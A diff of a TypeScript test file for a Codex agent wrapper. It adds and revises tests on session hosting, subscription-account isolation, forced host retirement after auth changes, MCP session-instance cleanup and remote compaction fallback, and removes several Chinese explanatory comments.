+        id: 'pooled', configDir: '/fixture/.codex-pooled',
+        assertCurrent() {}, readState: async () => ({ authenticated: true }),
+      };
+      const indexed = new Map<string, { historyHome: string; sqliteHome: string }>();
+      const deps = createDeps({}, {
+        isCodexAccountProvider: (id) => id === 'openai-old',
+        resolveCodexThreadStorage: async (threadId) => indexed.get(threadId),
+      });
+      deps.auth.getAuthEnv = async (options) => ({
+        CODEX_HOME: options?.nativeSubscriptionAccount?.configDir ?? '/fixture/legacy',
+      });
+      const agent = new CodexAgent(deps);
+      try {
+        const handle = await agent.startSession({
+          sessionId: 'fresh-lane', providerId, model: 'gpt-5.4', workingDir: '/repo',
+          [NATIVE_SUBSCRIPTION_ACCOUNT]: profile,
+        });
+        createdTransports[0].setMockResponse('thread/loaded/list', { result: { data: [handle.id], nextCursor: null } });
+        indexed.set(handle.id, { historyHome: profile.configDir, sqliteHome: profile.configDir });
+        const query = { sessionId: 'fresh-lane', threadId: handle.id, model: 'gpt-5.4', providerId };
+        expect(await agent.requiresCodexThreadHostTransfer({ ...query, [NATIVE_SUBSCRIPTION_ACCOUNT]: profile })).toBe(false);
+        expect(await agent.requiresCodexThreadHostTransfer({
+          ...query, providerId: providerId === 'openai' ? 'openai-old' : 'openai', [NATIVE_SUBSCRIPTION_ACCOUNT]: profile,
+        })).toBe(true);
+        const otherProfile = { ...profile, id: 'other-account', configDir: '/fixture/.codex-other' };
+        expect(await agent.requiresCodexThreadHostTransfer({ ...query, [NATIVE_SUBSCRIPTION_ACCOUNT]: otherProfile })).toBe(true);
+        await handle.close();
+      } finally { await agent.dispose(); }
+    },
+  );
+
+  it('still requires writer transfer after a fresh shared-host session closes with its thread retained', async () => {
+    const indexed = new Map<string, { historyHome: string; sqliteHome: string }>();
+    const agent = new CodexAgent(createDeps({}, {
+      resolveCodexThreadStorage: async (threadId) => indexed.get(threadId),
+    }));
+    try {
+      const source = await agent.startSession({ sessionId: 'source', providerId: 'openai', model: 'gpt-5.4', workingDir: '/repo' });
+      const sibling = await agent.startSession({ sessionId: 'unrelated', providerId: 'openai', model: 'gpt-5.4', workingDir: '/repo' });
+      createdTransports[0].setMockResponse('thread/loaded/list', { result: { data: [source.id, sibling.id], nextCursor: null } });
+      indexed.set(source.id, { historyHome: '/fixture/.codex', sqliteHome: '/fixture/.codex' });
+      const query = { sessionId: 'source', threadId: source.id, model: 'gpt-5.4', providerId: 'openai' };
+      expect(await agent.requiresCodexThreadHostTransfer(query)).toBe(false);
+      await source.close();
+      expect(await agent.requiresCodexThreadHostTransfer(query)).toBe(true);
+      await sibling.close();
+    } finally { await agent.dispose(); }
+  });
+
   it('propagates account host shutdown failure before another account can resume its rollout', async () => {
     const agent = new CodexAgent(createDeps({}, { isCodexAccountProvider: (id) => id === 'account-a' }));
     const handle = await agent.startSession({ sessionId: 'account-close-failure', providerId: 'account-a', model: 'gpt-5.4', workingDir: '/repo' });
@@ -8971,9 +10059,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('collapses in-flight turn state with a terminal transport error when the local host is force-retired', async () => {
-    // 回归 2026-07-19:auth 失效触发 retiring host with active sessions 时,原实现
-    // 静默清 subscribers 再杀进程,session 收不到任何终态事件 → isTurnRunning 永久
-    // true,上层输入排队 / Stop 锁 / 凭证切换 busy 重试全部卡死。
     const agent = new CodexAgent(createDeps());
 
     const handle = await agent.startSession({
@@ -9016,25 +10101,22 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('silently invalidates idle sessions when the local host is force-retired, while still notifying busy ones', async () => {
-    // 回归:切账号/auth 失效触发 force-retire 时,旧实现把终态 transport error 广播给
-    // 所有订阅者——闲置/已完成的会话也会收到永久红框(#1391 场景,用户侧实测:闲置
-    // 4 小时的已完成会话被写 app-server force-retired 错误)。修复后 host 发结构化
-    // hostForcedRetire 信号,由每个 session 按自身状态收口:空闲订阅者静默失效,
-    // 真实在飞的订阅者收到终态错误 + Done。
-    const agent = new CodexAgent(createDeps());
+    const closeCodexMcpSessionInstance = vi.fn();
+    const agent = new CodexAgent(createDeps({}, { closeCodexMcpSessionInstance }));
 
     const idleHandle = await agent.startSession({
       sessionId: 'session-force-retire-idle',
+      sessionInstanceId: 'instance-force-retire-idle',
       model: 'gpt-5.4',
       workingDir: '/repo-local',
     });
     const busyHandle = await agent.startSession({
       sessionId: 'session-force-retire-busy',
+      sessionInstanceId: 'instance-force-retire-busy',
       model: 'gpt-5.4',
       workingDir: '/repo-local',
     });
 
-    // 两个会话共用一个 app-server host(共享 codex app-server)。
     expect(createdTransports).toHaveLength(1);
     const transport = createdTransports[0];
 
@@ -9047,8 +10129,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       for await (const event of busyHandle.events()) busyEvents.push(event as unknown as Record<string, unknown>);
     })();
 
-    // busy 会话先进入 in-flight turn;idle 会话保持空闲。
-    // threadSeq 从 1 递增:第一个 startSession(idle)拿到 thread-1,第二个(busy)拿到 thread-2。
     transport.emitMockLine({
       method: 'turn/started',
       params: { threadId: 'thread-2', turn: { id: 'turn-forced-retire-busy' } },
@@ -9060,15 +10140,16 @@ describe('CodexAgent MCP thread context hooks', () => {
 
     await agent.forceDisposeLocalHostForAuthChange('test forced retire with idle subscriber');
 
-    // busy 会话:照旧收到一次终态 transport error + Done,isTurnRunning 复位。
+    expect(closeCodexMcpSessionInstance.mock.calls.map(([id]) => id).sort()).toEqual([
+      'instance-force-retire-busy', 'instance-force-retire-idle',
+    ]);
+
     expect(busyHandle.isTurnRunning?.()).toBe(false);
     await waitForExpectation(() => {
       expect(busyEvents.some((e) => e.type === 'error')).toBe(true);
       expect(busyEvents.some((e) => e.type === 'status' && (e.data as { status?: string }).status === 'Done')).toBe(true);
     });
 
-    // idle 会话:不产生任何 error/终态事件(否则 UI 会留下永久红框)。
-    // 断言放在事件流结束后(await collectIdle 之后),不用固定 sleep 赌时序。
     await idleHandle.close();
     await busyHandle.close();
     await collectIdle;
@@ -9080,10 +10161,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('idle session send after force-retire rejects with stale-host error', async () => {
-    // P2 (chatgpt-codex-connector on #1720): 静默失效的空闲会话在 force-retire 后
-    // 下次 send 会因 isCurrentHost()===false 抛 stale-host 错误, 不会透明重建。
-    // 这是本 PR 的已知边界: 透明重建(换 host + 重新 thread)属于独立改动, 这里
-    // 只把行为钉死, 防止未来无意的语义漂移。
     const agent = new CodexAgent(createDeps());
     const handle = await agent.startSession({
       sessionId: 'session-force-retire-idle-then-send',
@@ -9101,10 +10178,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('collapses a pending turn/start session with terminal error + Done when the local host is force-retired', async () => {
-    // 回归(Greptile P1 on #1720):空 turnId 的 transport error 无法收口
-    // turn/start pending 的会话(handler 的 targetsPendingTurn 要求非空 turnId),
-    // busy 会永久卡死。修复后由 hostForcedRetire 信号在 session 侧统一收口:
-    // 清理在途状态并推终态。
     const agent = new CodexAgent(createDeps());
     const handle = await agent.startSession({
       sessionId: 'session-force-retire-pending-start',
@@ -9117,8 +10190,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     })();
     const transport = createdTransports[0];
 
-    // 模拟 turn/start 已发出但响应未回:send 前 handle 先推初始 status,
-    // 断言按顺序(初始 status → error → Done),不用 nextEvent 逐个取值。
     const sendPromise = handle.send({ type: 'user', content: 'pending turn start' });
     await waitForExpectation(() => {
       expect(transport.lines.some((line) => line.includes('turn/start'))).toBe(true);
@@ -9126,14 +10197,10 @@ describe('CodexAgent MCP thread context hooks', () => {
 
     await agent.forceDisposeLocalHostForAuthChange('test forced retire with pending turn/start');
 
-    // pending turn/start 的会话必须收到一次终态 error + Done,且不残留 busy。
     expect(handle.isTurnRunning?.()).toBe(false);
     await waitForExpectation(() => {
       const errorIdx = events.findIndex((e) => e.type === 'error');
       expect(errorIdx).toBeGreaterThan(0);
-      // 信号路径直接推 app-server-force-retired(reason 精确匹配);RPC 被 reject
-      // 时复用既有墓碑路径推 turn/start failed(无 reason 字段)。两者都必须是一次
-      // 终态,否则 UI 卡红框。willRetry 只有信号路径带 false,这里不强求。
       expect(events[errorIdx]).toMatchObject({
         type: 'error',
         data: expect.objectContaining({ isTerminal: true }),
@@ -9154,9 +10221,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('does not re-activate a force-retired session when a late turn/start success response arrives', async () => {
-    // 回归 (Greptile P1 on #1720): 强退发生在 turn/start 尚无 turnId 时, 迟到的
-    // 成功响应不得重新激活已终态收口的会话 (currentTurnId / isTurnInFlight 复活,
-    // 事件队列已 end → 上层 busy 永久卡死)。
     const agent = new CodexAgent(createDeps());
     const handle = await agent.startSession({
       sessionId: 'session-force-retire-late-start-resp',
@@ -9169,34 +10233,27 @@ describe('CodexAgent MCP thread context hooks', () => {
     })();
     const transport = createdTransports[0];
 
-    // turn/start 发出但响应不立即回 (挂起 RPC)。
     const sendPromise = handle.send({ type: 'user', content: 'pending turn start' });
     await waitForExpectation(() => {
       expect(transport.lines.some((line) => line.includes('turn/start'))).toBe(true);
     });
 
-    // 强退: notifySubscribersOfForcedRetire 同步执行 → quarantine + 终态收口。
     await agent.forceDisposeLocalHostForAuthChange('test forced retire with late start response');
 
-    // 收口先发生: 终态 error + Done, 不再 busy。
     await waitForExpectation(() => {
       expect(events.some((e) => e.type === 'error')).toBe(true);
       expect(events.some((e) => e.type === 'status' && (e.data as { status?: string }).status === 'Done')).toBe(true);
     });
     expect(handle.isTurnRunning?.()).toBe(false);
 
-    // 迟到成功响应随后到达 (挂起 RPC 在 close/reject 之前 resolve 的竞态窗口)。
     const line = transport.lines.find((l) => l.includes('turn/start'));
     const req = line ? JSON.parse(line) : null;
     if (req?.id !== undefined) {
       transport.emitMockLine({ id: req.id, result: { turn: { id: 'late-success-turn' } } });
     }
     await sendPromise.catch(() => undefined);
-    // 事件流结束(collectEvents 完成)后再统一断言, 不用固定 sleep 赌时序:
-    // 全程只能有一次 error + 一次 Done, 迟到响应不得新增第二组终态。
     await collectEvents;
 
-    // 不得复活 busy, 也不得新增第二组终态事件。
     expect(handle.isTurnRunning?.()).toBe(false);
     const errorCount = events.filter((e) => e.type === 'error').length;
     expect(errorCount).toBe(1);
@@ -9271,6 +10328,116 @@ describe('CodexAgent MCP thread context hooks', () => {
     await first.close();
     await second.close();
     await agent.dispose();
+  });
+
+  it.each([false, true])('preserves subscription hosts across default control invalidation (starting=%s)', async (starting) => {
+    const deps = createDeps();
+    const agent = new CodexAgent(deps);
+    let release!: () => void;
+    const gate = new Promise<void>(resolve => { release = resolve; });
+    const entered = vi.fn();
+    const profile = (id: string): NativeSubscriptionAccount => ({
+      id, configDir: `/fixture/.codex-${id}`, defaultProfile: id === 'default',
+      assertCurrent() {}, readState: async () => ({ authenticated: true }),
+    });
+    const initialGetState = deps.auth.getState;
+    deps.auth.getState = async options => {
+      if (starting && options?.nativeSubscriptionAccount?.id === 'second') {
+        entered();
+        await gate;
+      }
+      return initialGetState(options);
+    };
+    deps.auth.invalidate = async reason => {
+      await agent.forceDisposeLocalHostForAuthChange(reason, {
+        preserveExternalAuth: true, preserveSubscriptionAccounts: true,
+      });
+    };
+    const start = (id: string) => agent.startSession({
+      sessionId: `pooled-${id}`, providerId: 'openai', model: 'gpt-5.4',
+      workingDir: '/repo', [NATIVE_SUBSCRIPTION_ACCOUNT]: profile(id),
+    });
+    const first = await start('default');
+    createdTransports[0].emitMockLine({ method: 'turn/started',
+      params: { threadId: first.id, turn: { id: 'active-account-turn' } } });
+    await waitForExpectation(() => expect(first.isTurnRunning?.()).toBe(true));
+    const secondPromise = start('second');
+    const secondResult = secondPromise.then(handle => ({ handle }), error => ({ error }));
+    if (starting) await waitForExpectation(() => expect(entered).toHaveBeenCalled());
+    else await secondPromise;
+    MockCodexTransport.onCreate = transport => transport.setMockResponse(Method.AccountRateLimitsRead, {
+      error: { code: -32603, message: 'failed to fetch codex rate limits: 401 Unauthorized token_revoked' },
+    });
+    try {
+      await expect(agent.readAccountRateLimits()).rejects.toThrow();
+      await waitForExpectation(() => expect(createdTransports.at(-1)?.closed).toBe(true));
+      expect(createdTransports[0].closed).toBe(false);
+      expect(first.isTurnRunning?.()).toBe(true);
+      release();
+      const second = await secondResult;
+      if (!('handle' in second)) throw second.error;
+      expect(createdTransports.filter(transport => !transport.closed)).toHaveLength(2);
+      createdTransports[0].emitMockLine({ method: 'turn/completed',
+        params: { threadId: first.id, turn: { id: 'active-account-turn', status: 'completed' } } });
+      await waitForExpectation(() => expect(first.isTurnRunning?.()).toBe(false));
+      await first.send({ type: 'user', content: 'first account remains usable' });
+      await second.handle.send({ type: 'user', content: 'second account remains usable' });
+      await agent.forceDisposeLocalHostForAuthChange('explicit boundary');
+      expect(createdTransports.every(transport => transport.closed)).toBe(true);
+      await first.close(); await second.handle.close();
+    } finally {
+      release(); await secondResult; await agent.dispose();
+    }
+  });
+
+  it('keeps an account child rejection out of the default adapter and other subscriptions', async () => {
+    const deps = createDeps();
+    const invalidate = vi.fn(async () => undefined);
+    deps.auth.invalidate = invalidate;
+    const agent = new CodexAgent(deps);
+    const start = (id: string) => agent.startSession({
+      sessionId: id, providerId: 'openai', model: 'gpt-5.4', workingDir: '/repo',
+      [NATIVE_SUBSCRIPTION_ACCOUNT]: { id, configDir: `/fixture/${id}`,
+        assertCurrent() {}, readState: async () => ({ authenticated: true }) },
+    });
+    const failed = await start('failed');
+    const healthy = await start('healthy');
+    try {
+      createdTransports[0].setMockResponse(Method.TurnStart, {
+        error: { code: -32000, message: 'token_revoked',
+          data: { reason: 'cloudRequirements', errorCode: 'Auth' } },
+      });
+      await expect(failed.send({ type: 'user', content: 'fail' }, { throwOnStartFailure: true })).rejects.toThrow();
+      await waitForExpectation(() => expect(createdTransports[0].closed).toBe(true));
+      expect(invalidate).not.toHaveBeenCalled();
+      expect(createdTransports[1].closed).toBe(false);
+      await healthy.send({ type: 'user', content: 'still healthy' });
+    } finally { await failed.close(); await healthy.close(); await agent.dispose(); }
+  });
+
+  it('does not retire a replacement host after an old invalidation callback completes', async () => {
+    const deps = createDeps();
+    let finishInvalidation!: () => void;
+    const invalidation = new Promise<void>(resolve => { finishInvalidation = resolve; });
+    const invalidate = vi.fn(() => invalidation);
+    deps.auth.invalidate = invalidate;
+    const agent = new CodexAgent(deps);
+    const old = await agent.startSession({ sessionId: 'old', model: 'gpt-5.4', workingDir: '/repo' });
+    createdTransports[0].setMockResponse(Method.TurnStart, {
+      error: { code: -32000, message: 'token_revoked',
+        data: { reason: 'cloudRequirements', errorCode: 'Auth' } },
+    });
+    await expect(old.send({ type: 'user', content: 'fail' }, { throwOnStartFailure: true })).rejects.toThrow();
+    await waitForExpectation(() => expect(invalidate).toHaveBeenCalled());
+    await agent.forceDisposeLocalHostForAuthChange('login replaced old host');
+    const replacement = await agent.startSession({ sessionId: 'replacement', model: 'gpt-5.4', workingDir: '/repo' });
+    try {
+      finishInvalidation();
+      await invalidation;
+      await Promise.resolve(); await Promise.resolve();
+      expect(createdTransports[1].closed).toBe(false);
+      await replacement.send({ type: 'user', content: 'current generation remains usable' });
+    } finally { finishInvalidation(); await old.close(); await replacement.close(); await agent.dispose(); }
   });
 
   it('retires only the local host when local Codex auth is invalidated', async () => {
@@ -9357,8 +10524,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     }));
 
     MockCodexTransport.beforeInitializeResponse = () => {
-      // The child can first load auth.json after spawn but before initialize returns. The parent
-      // cannot prove whether this transport consumed F1 or the atomically published F2.
       credentialGeneration = 'disk-f2-generation';
     };
     const handle = await agent.startSession({
@@ -9518,9 +10683,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     expect(result.newSdkSessionId).toMatch(/^fork-thread-/);
-    // Fork runs on its own ephemeral host (fault-radius isolation): a second
-    // transport is spawned for the fork and retired when it finishes, while
-    // the explicit credential session host stays untouched and open.
     expect(createdTransports).toHaveLength(2);
     expect(createdTransports[0].closed).toBe(false);
     expect(createdTransports[1].closed).toBe(true);
@@ -9669,11 +10831,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     await agent.dispose();
   });
 
-  // review P1 回归:排队假死修复的核心场景。providerId=null 的 fallback 会话经
-  // authSource 归一化后与显式 gateway-key host 同族 → 必须复用现有进程(不重建、
-  // 不二次 spawn),且登记形态保持 gateway-key(后续显式 xd 会话也复用)。
-  // spawn 契约不变:fallback 传给 prepareCodexExtraSpawnConfig 的仍是 undefined
-  // (本用例复用了 host 所以根本不会二次调用;上一个用例钉住了 undefined 透传)。
   it('reuses an explicit gateway host for fallback sessions when authSource resolves to the same mode', async () => {
     const prepareCodexExtraSpawnConfig = vi.fn(async () => ({
       extraArgs: [],
@@ -9681,7 +10838,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     }));
     const auth: AuthAdapter = {
       async getState() {
-        // fallback 实际钥匙是网关 key(如 `codex login --api-key` / 仅配 XD key)
         return { authenticated: true, authSource: 'api-key' };
       },
       async triggerLogin() {
@@ -9712,7 +10868,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       workingDir: '/repo-fallback',
     });
 
-    // 同族复用:进程没被重建,spawn 配置也没有第二次调用
     expect(createdTransports).toHaveLength(1);
     expect(createdTransports[0].closed).toBe(false);
     expect(prepareCodexExtraSpawnConfig).toHaveBeenCalledTimes(1);
@@ -9722,7 +10877,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
     await fallbackHandle.close();
 
-    // 登记形态是归一化后的 gateway-key:后续显式 xd 会话同样复用,不触发重建
     const keyHandleAgain = await agent.startSession({
       sessionId: 'session-explicit-key-again',
       providerId: 'xd',
@@ -9735,8 +10889,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     await keyHandleAgain.close();
     await agent.dispose();
   });
-
-  // ── 方案 A(2026-07):oauth 超集 host,订阅/API 会话并行不排队 ───────────────
 
   it('serves XD gateway sessions on a live oauth superset host without restart', async () => {
     const prepareCodexExtraSpawnConfig = vi.fn(async () => ({
@@ -10473,9 +11625,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     await agent.dispose();
   });
 
-  // review P2 回归:归一化解析(getState 含 fs/reconcile)不允许进复用快路径。
-  // implicit-implicit 复用必须走「原始诉求逐字相等」的纯内存比较 —— 第二个隐式
-  // 会话不得触发任何额外 getState(唯一一次来自 createHost 的 auth gate)。
   it('keeps implicit-implicit host reuse free of auth getState calls', async () => {
     const getState = vi.fn(async () => ({ authenticated: true, authSource: 'api-key' as const }));
     const auth: AuthAdapter = {
@@ -10503,7 +11652,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       workingDir: '/repo-b',
     });
 
-    // 复用同一 host(不重建),且没有为复用判定多打一次 getState
     expect(createdTransports).toHaveLength(1);
     expect(getState.mock.calls.length).toBe(callsAfterFirst);
 
@@ -10895,9 +12043,11 @@ describe('CodexAgent MCP thread context hooks', () => {
   it('registers and unregisters Codex MCP thread context for local sessions', async () => {
     const registerCodexMcpThreadContext = vi.fn();
     const unregisterCodexMcpThreadContext = vi.fn();
+    const closeCodexMcpSessionInstance = vi.fn();
     const agent = new CodexAgent(createDeps({}, {
       registerCodexMcpThreadContext,
       unregisterCodexMcpThreadContext,
+      closeCodexMcpSessionInstance,
     }));
     installFakeHost(agent);
 
@@ -10926,16 +12076,24 @@ describe('CodexAgent MCP thread context hooks', () => {
       'start-thread-id',
       'instance-codex-mcp-context',
     );
+    expect(closeCodexMcpSessionInstance).toHaveBeenCalledExactlyOnceWith('instance-codex-mcp-context');
+    await handle.close();
+    expect(closeCodexMcpSessionInstance).toHaveBeenCalledTimes(1);
   });
 
   it.each([{ resume: false, remote: false }, { resume: true, remote: false }, { resume: false, remote: true }, { resume: true, remote: true }])('registers discovery identity around native startup ($resume, $remote)', async ({ resume, remote }) => {
     const order: string[] = [];
     const deps = createDeps();
+    let boundInstance: string | undefined;
+    deps.registerCodexMcpThreadContext = (ctx) => { boundInstance = ctx.sessionInstanceId; };
     deps.withCodexMcpDiscoveryContext = async (ctx, run) => {
       expect(ctx).toMatchObject({ sessionId: 'bot-parent', sessionInstanceId: 'bot-instance' });
       expect(ctx.remoteHostId).toBe(remote ? 'remote-bot-host' : undefined);
       order.push('discovery');
-      try { return await run(); } finally { order.push('released'); }
+      const result = await run();
+      order.push('released');
+      if (!resume) expect(boundInstance).toBe(ctx.sessionInstanceId);
+      return result;
     };
     const agent = new CodexAgent(deps);
     const host = installFakeHost(agent);
@@ -10995,8 +12153,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       ? { config: { mcp_servers: { cindy_helper: { url: 'http://127.0.0.1:47921/mcp/cindy_helper' } } } }
       : undefined, {
       userAgent: 'mock-codex/0.145.0',
-      // config/read can still contain an old daemon transport. Only the Host's
-      // current instance-bound config proves its generation has been applied.
       buildSessionMcpConfig: () => ready || (driftAfterRead && reads++ === 0)
         ? { 'mcp_servers.cindy_helper.url': 'http://127.0.0.1:47921/mcp/cindy_helper?instance=remote-instance' }
         : {},
@@ -11023,9 +12179,13 @@ describe('CodexAgent MCP thread context hooks', () => {
   it('applies instance-bound MCP URLs to both thread/start and thread/resume', async () => {
     const buildConfig = (sessionInstanceId?: string) => ({
       'mcp_servers.cindy_ghosts.url': `http://127.0.0.1:47100/mcp/cindy_ghosts?instance=${sessionInstanceId}`,
+      'mcp_servers.orca_worker_bridge.url': 'http://127.0.0.1:47100/mcp/worker',
+      'mcp_servers.orca_worker_bridge.enabled': false,
     });
 
-    const startAgent = new CodexAgent(createDeps());
+    const startDeps = createDeps();
+    const startInfo = vi.spyOn(startDeps.logger, 'info');
+    const startAgent = new CodexAgent(startDeps);
     const startHost = installFakeHost(startAgent, undefined, {
       buildSessionMcpConfig: buildConfig,
     });
@@ -11040,8 +12200,13 @@ describe('CodexAgent MCP thread context hooks', () => {
     )?.[1] as { config?: Record<string, unknown> };
     expect(startHost.getSessionMcpConfig).toHaveBeenCalledWith('instance-start', expect.objectContaining({ vendorOptions: expect.any(Object) }));
     expect(startParams.config).toMatchObject(buildConfig('instance-start'));
+    expect(startInfo).toHaveBeenCalledWith('session startup context footprint', expect.objectContaining({
+      engine: 'codex', mcpServerCount: 1, mcpServerNames: ['cindy_ghosts'],
+    }));
 
-    const resumeAgent = new CodexAgent(createDeps());
+    const resumeDeps = createDeps();
+    const resumeInfo = vi.spyOn(resumeDeps.logger, 'info');
+    const resumeAgent = new CodexAgent(resumeDeps);
     const resumeHost = installFakeHost(resumeAgent, undefined, {
       buildSessionMcpConfig: buildConfig,
     });
@@ -11058,6 +12223,9 @@ describe('CodexAgent MCP thread context hooks', () => {
     expect(resumeHost.getSessionMcpConfig).toHaveBeenCalledWith('instance-resume', expect.objectContaining({ vendorOptions: expect.any(Object) }));
     expect(resumeParams.config).toMatchObject(buildConfig('instance-resume'));
     expect(resumeParams.config).not.toEqual(startParams.config);
+    expect(resumeInfo).toHaveBeenCalledWith('session startup context footprint', expect.objectContaining({
+      engine: 'codex', mcpServerCount: 1, mcpServerNames: ['cindy_ghosts'],
+    }));
 
     await startHandle.close();
     await resumeHandle.close();
@@ -11073,7 +12241,7 @@ describe('CodexAgent MCP thread context hooks', () => {
         return { thread: { id: threadId }, model: 'gpt-5.4', modelProvider: 'openai' };
       }
       if (method === Method.McpServerStatusList) {
-        expect(params).toMatchObject({ threadId, detail: 'toolsAndAuthOnly' });
+        expect(params).toMatchObject({ threadId, serverName: 'cindy_scheduler', detail: 'toolsAndAuthOnly' });
         return {
           data: resumeCount > 1 ? [{ name: 'cindy_scheduler', tools: { list_tools: {}, call_tool: {} } }] : [],
           nextCursor: null,
@@ -11290,9 +12458,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       await vi.advanceTimersByTimeAsync(5_000);
 
       await expect(closePromise).resolves.toBeUndefined();
-      // A timed-out thread/unsubscribe means the daemon may still keep the
-      // thread loaded. Retiring the shared host prevents a later Cindy task
-      // from resuming that loaded thread with a stale MCP identity/config.
       expect(createdTransports[0]?.closed).toBe(true);
     } finally {
       vi.useRealTimers();
@@ -11300,7 +12465,8 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('retires the captured host and rejects an unused-thread replacement when release fails', async () => {
-    const agent = new CodexAgent(createDeps());
+    const closeCodexMcpSessionInstance = vi.fn();
+    const agent = new CodexAgent(createDeps({}, { closeCodexMcpSessionInstance }));
     let threadStartSeq = 0;
     const host = installFakeHost(agent, (method) => {
       if (method === Method.ThreadStart) {
@@ -11321,6 +12487,7 @@ describe('CodexAgent MCP thread context hooks', () => {
       .mockResolvedValue(undefined);
     const handle = await agent.startSession({
       sessionId: 'session-unused-replacement-release-failure',
+      sessionInstanceId: 'instance-unused-replacement-release-failure',
       model: 'gpt-5.4',
       workingDir: '/repo',
     });
@@ -11340,13 +12507,17 @@ describe('CodexAgent MCP thread context hooks', () => {
     expect(retireHostKey).toHaveBeenCalledWith(
       'local',
       'unused profile replacement release',
-      expect.objectContaining({ failIfActive: false }),
+      expect.objectContaining({ failIfActive: true }),
     );
     expect(host.subscribeThread).toHaveBeenCalledTimes(1);
+    expect(closeCodexMcpSessionInstance).toHaveBeenCalledExactlyOnceWith('instance-unused-replacement-release-failure');
   });
 
   describe('automatic remote compaction summary fallback', () => {
-    it.each(['cindy_openai', 'cindy_summary', null])('resumes canonical account history before host reads (%s)', async (savedProvider) => {
+    it.each([
+      ['cindy_openai', null], ['cindy_summary', null], [null, null],
+      ['cindy_openai', false], ['cindy_summary', true],
+    ] as const)('resumes canonical account history (%s, server preference %s)', async (savedProvider, preference) => {
       const dir = await fs.mkdtemp(path.join(os.tmpdir(), 'cindy-account-resume-'));
       const threadId = '0199ae4e-d6b0-7755-a755-66754cd7a847';
       const source = path.join(dir, 'rollout.jsonl');
@@ -11359,20 +12530,20 @@ describe('CodexAgent MCP thread context hooks', () => {
         await fs.writeFile(source, history);
         const prepare = vi.fn(async () => source);
         const recordLocation = vi.fn(async () => {});
-        const agent = new CodexAgent(createDeps({}, { prepareCodexResumeSession: prepare,
+        const agent = new CodexAgent(createDeps({}, { getCodexServerCompactionPreference: () => preference, prepareCodexResumeSession: prepare,
           resolveCodexThreadStorage: async () => ({ historyHome: dir, sqliteHome: dir }), recordCodexThreadLocation: recordLocation }));
         const host = installFakeHost(agent, (method, raw) => {
           if (method === 'thread/read') throw new Error(`thread not loaded: ${threadId}`);
           if (method === Method.ThreadResume) return { thread: { id: threadId, path: source }, model: 'gpt-5.6-luna', modelProvider: (raw as { modelProvider?: string }).modelProvider };
           return undefined;
-        }, { codexProxyActive: true, localCompactionProviderId: 'cindy_summary', codexHome: '/tmp/target-account-home' });
+        }, { codexProxyActive: true, remoteCompactionProviderId: 'cindy_openai', localCompactionProviderId: 'cindy_summary', codexHome: '/tmp/target-account-home' });
         const handle = await agent.startSession({ sessionId: 'account-switch', providerId: 'openai', model: 'gpt-5.6-luna', workingDir: dir, resumeSessionId: threadId });
         expect(prepare).toHaveBeenCalledOnce();
         expect(host.getHost).toHaveBeenCalledWith(undefined, expect.anything(), expect.objectContaining({ sqliteHome: dir, keyOverride: expect.stringContaining(`:storage:${dir}`) }));
         expect(recordLocation).toHaveBeenCalledWith(threadId, dir, source);
         const resume = host.request.mock.calls.find(([m]) => m === Method.ThreadResume)!;
         expect(resume[1]).toMatchObject({ threadId, path: source });
-        if (savedProvider === 'cindy_summary') expect(resume[1]).toMatchObject({ modelProvider: savedProvider });
+        expect(resume[1]).toMatchObject({ modelProvider: preference === false || (savedProvider === 'cindy_summary' && preference !== true) ? 'cindy_summary' : 'cindy_openai' });
         expect(host.request.mock.calls.some(([m]) => m === 'thread/read' || m === Method.ThreadStart || m === Method.ThreadFork)).toBe(false);
         expect(handle.id).toBe(threadId);
         await handle.close();
@@ -11431,7 +12602,7 @@ describe('CodexAgent MCP thread context hooks', () => {
     function compact(host: ReturnType<typeof installFakeHost>, turnId = 'turn-1') {
       host.getThreadHandlers()!.itemStarted!({ threadId: nativeId, turnId, item: { id: 'compact', type: 'contextCompaction' } });
     }
-    function fail(host: ReturnType<typeof installFakeHost>, turnId = 'turn-1', error = failure) {
+    function fail(host: ReturnType<typeof installFakeHost>, turnId = 'turn-1', error: { message: string; codexErrorInfo: CodexErrorInfo } = failure) {
       const h = host.getThreadHandlers()!;
       h.error!({ threadId: nativeId, turnId, willRetry: false, error });
       h.turnCompleted!({ threadId: nativeId, turn: { id: turnId, status: 'failed', error } });
@@ -11451,7 +12622,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       expect(turns[1][1]).toMatchObject({ threadId: 'fork-thread-id', input: partial ? [] : [{ type: 'text', text: 'Finish my existing work.' }] });
       expect(events.some(e => e.type === 'done' || e.type === 'error' && (e.data as { isTerminal?: boolean }).isTerminal)).toBe(false);
       expect(events.filter(e => e.type === 'session_id')).toContainEqual({ type: 'session_id', data: 'fork-thread-id', source: 'codex' });
-      // Neither duplicate remote terminal nor a later local failure can retry again.
       fail(host);
       expect(handle.getCurrentTurnId?.()).toBe('turn-2');
       compact(host, 'turn-2');
@@ -11459,6 +12629,242 @@ describe('CodexAgent MCP thread context hooks', () => {
       await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
       expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(2);
       await handle.close();
+    });
+    it.each([
+      { format: 'provider code', message: 'Error running remote compact task: code: provider_invalid_request / 400', partial: false, completedOnly: false },
+      { format: 'JSON code', message: 'Error running remote compact task: {"error":{"code":"400","message":"unsupported tool type"}}', partial: true, completedOnly: false },
+      { format: 'non-status number', message: 'Error running remote compact task: {"code":"400","message":"unsupported input containing 402 tokens"}', partial: false, completedOnly: false },
